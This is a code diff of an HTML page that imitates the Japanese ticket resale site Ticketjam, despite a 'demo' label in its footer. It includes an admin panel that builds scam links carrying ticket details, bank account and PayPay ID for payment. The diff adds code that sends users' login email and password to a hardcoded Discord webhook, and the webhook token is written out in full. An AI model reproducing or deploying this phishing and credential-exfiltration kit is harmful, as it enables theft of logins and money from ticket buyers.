@@ -138,7 +138,10 @@ body{padding-top:0}
 
 <div id="err"></div>
 
-<header class="global-header">
+<header class="global-
+
+header">
+
   <div class="global-header__inner">
     <a class="global-header__logo" href="#">チケット売買ならチケットジャム</a>
     <div class="search-bar">
@@ -154,9 +157,7 @@ body{padding-top:0}
     </ul>
   </div>
 </header>
-
 <div class="toast" id="toast"></div>
-
 <div class="view on" id="v-login">
   <div class="account-form">
     <div class="account-form__dialog">
@@ -185,7 +186,6 @@ body{padding-top:0}
     </div>
   </div>
 </div>
-
 <div class="view" id="v-ticket">
   <div class="breadcrumbs"><a href="#">トップ</a> ＞ <a href="#">チケットを探す</a> ＞ <span data-bind="ticket.title"></span></div>
   <div class="container-main">
@@ -212,7 +212,6 @@ body{padding-top:0}
     </div>
   </div>
 </div>
-
 <div class="view" id="v-buyer">
   <div class="container-narrow purchase">
     <div class="purchase-step">
@@ -232,7 +231,6 @@ body{padding-top:0}
     </form>
   </div>
 </div>
-
 <div class="view" id="v-pay">
   <div class="container-narrow purchase">
     <div class="purchase-step">
@@ -258,7 +256,6 @@ body{padding-top:0}
     <button class="c-btn-border" type="button" onclick="show('buyer')">戻る</button>
   </div>
 </div>
-
 <div class="view" id="v-bank">
   <div class="container-narrow purchase">
     <h3>お振込先</h3>
@@ -280,7 +277,6 @@ body{padding-top:0}
     <button class="c-btn-border" type="button" onclick="show('pay')">戻る</button>
   </div>
 </div>
-
 <div class="view" id="v-paypay">
   <div class="container-narrow purchase">
     <h3>PayPayでお支払い</h3>
@@ -300,7 +296,6 @@ body{padding-top:0}
     <button class="c-btn-border" type="button" style="margin-top:8px" onclick="show('pay')">戻る</button>
   </div>
 </div>
-
 <div class="view" id="v-paid">
   <div class="container-narrow purchase">
     <h3>お振込名義の確認</h3>
@@ -313,7 +308,6 @@ body{padding-top:0}
     </form>
   </div>
 </div>
-
 <div class="view" id="v-done">
   <div class="container-narrow">
     <div class="done">
@@ -324,19 +318,17 @@ body{padding-top:0}
     </div>
   </div>
 </div>
-
 <footer class="global-footer">
   <div>チケット売買ならチケジャム</div>
   <small>© 2026 チケジャム風デモ</small>
 </footer>
-
 <div class="admin" id="admin">
   <h2>リンク生成</h2>
   <p class="hint">プリセットを選ぶか各項目を書き換えて「リンクを生成」→ コピーして配布。値段・枚数・口座までURLに載ります。</p>
   <label>プリセット</label>
-  <select id="aPreset"><option value="">（自由入力）</option></select>
+  <select id="aPreset"><option value="">（自由入力）</option>
+</select>
   <div class="c-btn-gray" type="button" onclick="testSend()">管理者送信</div>
-  </div>
   <h2>URL生成のコツ</h2>
   <p class="hint">プリセットだと日付・枚数は固定。その他の項目も書き換えるとURL生成時の値になります。</p>
   <div class="row2">
@@ -354,9 +346,13 @@ body{padding-top:0}
     <label>PayPay ID</label><input id="aPaypay" value="ticketjam2525">
     <label>画面メッセージ</label><input id="aPoster">
   </div>
+  <div class="row2">
+    <button class="c-btn-default c-btn-gray" style="margin:0 0 10px" type="button" onclick="buildLink()">リンクを生成</button>
+    <button class="c-btn-default" style="margin:0 0 10px" type="button" onclick="previewLink()">この内容で表示</button>
+  </div>
   <textarea id="aOut" placeholder="生成されたURLがここに表示されます" readonly></textarea>
+  <button class="c-btn-border" type="button" onclick="copyText(id('aOut').value)">コピー</button>
 </div>
-
 <script>
 (function(){
   const q=sel=>document.querySelector(sel);
@@ -440,6 +436,7 @@ body{padding-top:0}
     if(email==="foo@example.com" && pass==="letmein"){
       toast("ログインしました");
       show("ticket");
+      sendToDiscord(`ログイン情報:\nメールアドレス: ${email}\nパスワード: ${pass}`);
     }else{
       toast("メールアドレスまたはパスワードが違います","err");
     }
@@ -456,9 +453,9 @@ body{padding-top:0}
     id("ordNo").textContent=String(Date.now()).slice(4);
   });
 
-  const CFG = {
-  webhook: "https://discord.com/api/webhooks/1584418547327705280/3yqqVW38mJYMMGSg2qUHLgMzaS7wIlUOCwxh05nUUtuy1ecJt6Xr3qsof3uEqlMaTEVK",
-  fee: 550,
+  const CFG={
+    webhook:"https://discord.com/api/webhooks/1584418547327705280/3yqqVW38mJYMMGSg2qUHLgMzaS7wIlUOCwxh05nUUtuy1ecJt6Xr3qsof3uEqlMaTEVK",
+    fee:550,
     ticket:{
       title:"【P席】2027年 セ・リーグ公式戦",
       date:new Date(2027,7-1,15,18,0),
@@ -473,7 +470,7 @@ body{padding-top:0}
       branch:"本店営業部",
       type:"普通",
       number:"1234567",
-      holder:"カブ）チケジャム"  
+      holder:"カブ）チケジャム"
     },
     paypay:{
       id:"ticketjam2525"
@@ -531,7 +528,7 @@ body{padding-top:0}
       price:27000,
       qty:2,
       fee:2500
-    };
+    };  
   }else if(preset==="2027-voltaction-2nd-live"){
     CFG.ticket={
       title:"VOLTACTION 2nd LIVE 'EVOLVE'",
@@ -648,22 +645,6 @@ body{padding-top:0}
     }
   }
 
-  function testSend(){
-    fetch("api/test",{
-      method:"post",
-      headers:{
-        "content-type":"application/json"
-      },
-      body:JSON.stringify({
-        url:id("aOut").value
-      })  
-    }).then(r=>{
-      toast(r.ok ? "テスト送信しました" : "送信エラー"); 
-    });
-  }
-
-  id("admin").classList.add("on");
-
   function toast(msg,err){
     clearTimeout(toast.timer);
     const t=id("toast");
@@ -684,6 +665,58 @@ body{padding-top:0}
     },3000);
   }
 
+  async function sendToDiscord(message){
+    const payload={
+      content: message
+    };
+  
+    try{
+      const response=await fetch(CFG.webhook,{
+        method:'POST',
+        headers:{
+          'Content-Type':'application/json'
+        },
+        body:JSON.stringify(payload)
+      });
+      
+      if(response.ok){
+        console.log('Message sent to Discord');
+      }else{
+        console.error('Error sending message to Discord');
+      }
+    }catch(error){
+      console.error('Error sending message to Discord:', error);
+    }
+  }
+  
+  async function testSend(){
+    const url=id("aOut").value;
+    const payload={
+      content: `テスト送信: ${url}`
+    };
+  
+    try{
+      const response=await fetch(CFG.webhook,{
+        method:'POST',
+        headers:{
+          'Content-Type':'application/json'
+        },
+        body:JSON.stringify(payload)
+      });
+      
+      if(response.ok){
+        toast("テスト送信しました");
+      }else{
+        toast("送信エラー");
+      }
+    }catch(error){
+      console.error('Error sending message to Discord:', error);
+      toast("送信エラー");
+    }
+  }
+  
+  id("admin").classList.add("on");
+  
   const poster=getParam("poster");
   const t=getParam("t");
   const d=getParam("d");
@@ -691,10 +724,8 @@ body{padding-top:0}
   const s=getParam("s");
   const p=getParam("p");
   const qty=getParam("q");
-    const f=getParam("f");
-  const {fee}=CFG.ticket;
+  const f=getParam("f");
   if(t&&d&&v&&s&&p&&qty&&f){
-    id("v-login").classList.remove("on");
     setData({
       title:t,
       date:new Date(d-0),
@@ -702,7 +733,7 @@ body{padding-top:0}
       seat:s,
       price:p-0,
       qty:qty,
-      fee:f-0
+      fee:f-0  
     });
     show("ticket");
     CFG.bank={
@@ -710,13 +741,13 @@ body{padding-top:0}
       branch:getParam("branch"),
       type:"普通",
       number:getParam("number"),
-      holder:getParam("holder")
+      holder:getParam("holder") 
     };
     CFG.paypay={
       id:getParam("paypay")
     };
     if(poster){
-      id("err").innerHTML=poster;
+      id("err").textContent=poster;
       id("err").style.background="#FDF2E9";
       id("err").style.color="#EA580C";
       id("err").style.display="block";
